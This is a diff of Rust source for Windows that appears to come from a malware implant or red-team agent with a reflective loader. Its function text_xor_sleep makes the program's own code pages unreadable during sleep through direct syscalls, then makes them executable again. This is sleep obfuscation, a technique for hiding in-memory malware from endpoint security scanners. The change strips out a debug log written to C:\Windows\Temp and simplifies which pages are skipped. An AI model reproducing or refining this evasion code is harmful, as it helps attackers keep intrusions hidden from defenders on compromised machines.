@@ -108,21 +108,18 @@ pub fn masked_sleep(duration: std::time::Duration, key: &mut [u8; 32]) {
     for b in key.iter_mut() { *b ^= mask; }
 }
 
-/// Hides .text (excluding the pages containing this function) behind PAGE_NOACCESS
-/// during sleep, then restores PAGE_EXECUTE_READ. Returns true if hiding was
-/// performed (sleep was handled internally). Returns false if text bounds are
-/// unknown — caller must sleep.
+/// Hides .text behind PAGE_NOACCESS during sleep, then restores PAGE_EXECUTE_READ.
+/// Returns true if hiding was performed. Returns false if text bounds are unknown.
 ///
-/// PAGE_NOACCESS (not PAGE_READWRITE+XOR) is used because Windows 11 24H2 CI
-/// policy prevents re-executing image pages that have been written to since
-/// their last executable mapping — even when NtProtectVirtualMemory returns
-/// STATUS_SUCCESS. NOACCESS never writes to the page, so the image-clean flag
-/// is preserved and the RX restore always succeeds.
+/// PAGE_NOACCESS preserves the image-clean flag required by Win11 24H2 CI policy —
+/// pages written to (even with XOR+RW) lose the clean flag and cannot be re-executed
+/// after permission restore. NOACCESS never writes, so RX restore always succeeds.
 ///
-/// Skip pages (the pages this loop runs from, nt_protect, dm_syscall) are
-/// left PAGE_EXECUTE_READ throughout so Sleep() returns into live code.
+/// #[inline(never)] keeps the entire function body in a contiguous 1–2 page region.
+/// Two self_pages cover that region; nt_protect and dm_syscall pages are also skipped
+/// so those callees stay executable while .text is hidden.
 #[cfg(all(target_os = "windows", feature = "udrl"))]
-#[inline(always)]
+#[inline(never)]
 fn text_xor_sleep(duration: std::time::Duration, _mask: u8) -> bool {
     use core::sync::atomic::Ordering;
     use windows_sys::Win32::System::Memory::{PAGE_EXECUTE_READ, PAGE_NOACCESS};
@@ -136,123 +133,62 @@ fn text_xor_sleep(duration: std::time::Duration, _mask: u8) -> bool {
     unsafe { core::arch::asm!("lea {}, [rip]", out(reg) cur_rip, options(nostack, nomem)) };
     let self_page0 = cur_rip & !0xFFF;
     let self_page1 = self_page0.wrapping_add(0x1000);
-    let self_page2 = self_page0.wrapping_add(0x2000);
-    let self_page3 = self_page0.wrapping_add(0x3000);
-    let caller_page = (masked_sleep as *const u8 as usize) & !0xFFF;
     let np_page = (crate::syscall::nt_protect as unsafe fn(isize, *mut *mut u8, *mut usize, u32, *mut u32) -> i32 as *const u8 as usize) & !0xFFF;
     let dm_page = (crate::syscall::dm_syscall as unsafe extern "C" fn(u32, u64, u64, u64, u64, u64, u64) -> i32 as *const u8 as usize) & !0xFFF;
 
     macro_rules! skip {
         ($a:expr) => {
-            $a == self_page0 || $a == self_page1 || $a == self_page2 || $a == self_page3
-            || $a == caller_page || $a == np_page || $a == dm_page
+            $a == self_page0 || $a == self_page1 || $a == np_page || $a == dm_page
         };
     }
 
     let ms = duration.as_millis().min(u32::MAX as u128) as u32;
-    let mut enc_bits = [0u64; 32];
+    let mut hidden = [0u64; 32]; // bitset of hidden page indices (covers up to 2048 pages = 8 MB)
 
-    // Stack-only data collection — no std calls while pages may be NOACCESS.
-    // hide_fails / restore_fails: [idx(u16), ret(u32)] packed as u64 per entry.
-    let mut hide_errs   = [0u64; 16];
-    let mut hide_err_n  = 0usize;
-    let mut rest_errs   = [0u64; 16];
-    let mut rest_err_n  = 0usize;
-
-    let target_off  = 0x9D000usize; // page idx=157
-    let target_addr = unsafe { base.add(target_off) } as usize;
-    let target_skip = skip!(target_addr);
-
-    // Hide loop
+    // Hide non-skip pages
     let mut off = 0usize;
     while off < size {
-        let page_bytes = 0x1000usize.min(size - off);
         let mut page_ptr = unsafe { base.add(off) };
         let page_addr = page_ptr as usize;
         if !skip!(page_addr) {
-            let mut sz = page_bytes;
+            let mut sz = 0x1000usize.min(size - off);
             let mut old: u32 = 0;
             let ret = unsafe { crate::syscall::nt_protect(
-                crate::syscall::CURRENT_PROCESS, &mut page_ptr, &mut sz,
-                PAGE_NOACCESS, &mut old,
+                crate::syscall::CURRENT_PROCESS, &mut page_ptr, &mut sz, PAGE_NOACCESS, &mut old,
             ) };
             let idx = off >> 12;
-            if ret == 0 {
-                if idx < 2048 { enc_bits[idx >> 6] |= 1u64 << (idx & 63); }
-            } else if hide_err_n < 16 {
-                hide_errs[hide_err_n] = ((idx as u64) << 32) | (ret as u32 as u64);
-                hide_err_n += 1;
+            if ret == 0 && idx < 2048 {
+                hidden[idx >> 6] |= 1u64 << (idx & 63);
             }
         }
         off += 0x1000;
     }
-
-    let enc2       = enc_bits[2];
-    let idx157_set = (enc2 >> 29) & 1;
 
     unsafe { Sleep(ms) };
 
-    // Restore loop — only stack writes, no std calls.
+    // Restore hidden pages to PAGE_EXECUTE_READ
     let mut off = 0usize;
     while off < size {
         let idx = off >> 12;
-        let was_hidden = idx < 2048 && (enc_bits[idx >> 6] >> (idx & 63)) & 1 != 0;
-        if was_hidden {
-            let page_bytes = 0x1000usize.min(size - off);
+        if idx < 2048 && (hidden[idx >> 6] >> (idx & 63)) & 1 != 0 {
             let mut page_ptr = unsafe { base.add(off) };
-            let mut sz = page_bytes;
+            let mut sz = 0x1000usize.min(size - off);
             let mut old: u32 = 0;
-            let ret = unsafe { crate::syscall::nt_protect(
-                crate::syscall::CURRENT_PROCESS, &mut page_ptr, &mut sz,
-                PAGE_EXECUTE_READ, &mut old,
+            let _ = unsafe { crate::syscall::nt_protect(
+                crate::syscall::CURRENT_PROCESS, &mut page_ptr, &mut sz, PAGE_EXECUTE_READ, &mut old,
             ) };
-            if ret != 0 && rest_err_n < 16 {
-                rest_errs[rest_err_n] = ((idx as u64) << 32) | (ret as u32 as u64);
-                rest_err_n += 1;
-            }
         }
         off += 0x1000;
     }
 
-    // Full-range restore.
-    let mut full_base = base;
-    let mut full_size = size;
-    let mut old2: u32 = 0;
-    let full_ret = unsafe { crate::syscall::nt_protect(
-        crate::syscall::CURRENT_PROCESS, &mut full_base, &mut full_size,
-        PAGE_EXECUTE_READ, &mut old2,
-    ) };
-
-    // All pages should now be RX. Safe to call std code.
+    // Safety-net full-range restore (catches any pages the per-page loop missed)
     {
-        use std::fmt::Write as FmtWrite;
-        use std::io::Write as IoWrite;
-        let mut log = String::with_capacity(4096);
-        let _ = writeln!(log, "=== txs base={:#x} size={:#x} ===", base as usize, size);
-        let _ = writeln!(log, "sp0={:#x} sp1={:#x} sp2={:#x} sp3={:#x}", self_page0, self_page1, self_page2, self_page3);
-        let _ = writeln!(log, "caller={:#x} np={:#x} dm={:#x}", caller_page, np_page, dm_page);
-        let _ = writeln!(log, "target(idx=157,off=0x9d000)={:#x} skip={}", target_addr, target_skip);
-        let _ = writeln!(log, "enc[2]={:#018x} idx157_set={}", enc2, idx157_set);
-        let _ = writeln!(log, "hide_errs={}", hide_err_n);
-        for i in 0..hide_err_n {
-            let idx = (hide_errs[i] >> 32) as u32;
-            let ret = hide_errs[i] as u32;
-            let _ = writeln!(log, "  HIDE_FAIL idx={} ret={:#010x}", idx, ret);
-        }
-        let _ = writeln!(log, "restore_errs={}", rest_err_n);
-        for i in 0..rest_err_n {
-            let idx = (rest_errs[i] >> 32) as u32;
-            let ret = rest_errs[i] as u32;
-            let _ = writeln!(log, "  RESTORE_FAIL idx={} ret={:#010x}", idx, ret);
-        }
-        let _ = writeln!(log, "full_ret={:#010x} old2={:#x}", full_ret as u32, old2);
-        let _ = writeln!(log, "=== end ===\n");
-
-        if let Ok(mut f) = std::fs::OpenOptions::new().create(true).append(true)
-            .open("C:\\Windows\\Temp\\dm_diag.txt")
-        {
-            let _ = f.write_all(log.as_bytes());
-        }
+        let mut p = base;
+        let mut sz = size;
+        let mut old: u32 = 0;
+        let _ = unsafe { crate::syscall::nt_protect(
+            crate::syscall::CURRENT_PROCESS, &mut p, &mut sz, PAGE_EXECUTE_READ, &mut old,
+        ) };
     }
 
     true
